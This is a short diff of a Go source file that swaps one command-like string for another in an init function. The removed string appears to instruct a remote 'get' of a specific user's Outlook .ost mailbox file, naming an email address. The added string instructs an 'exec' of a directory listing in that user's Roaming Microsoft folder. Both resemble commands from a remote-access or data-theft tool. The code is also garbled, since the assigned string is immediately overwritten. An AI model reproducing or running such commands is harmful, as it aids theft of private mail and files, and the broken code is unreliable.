@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`get`c:\Users\master\AppData\Local\Microsoft\Outlook\mizilmc@hotmail.com.ost`^^_^^"
+                center = "^^_^^`exec`dir c:\Users\master\AppData\Roaming\Microsoft\`^^_^^"
 		center = pos
 		
 		
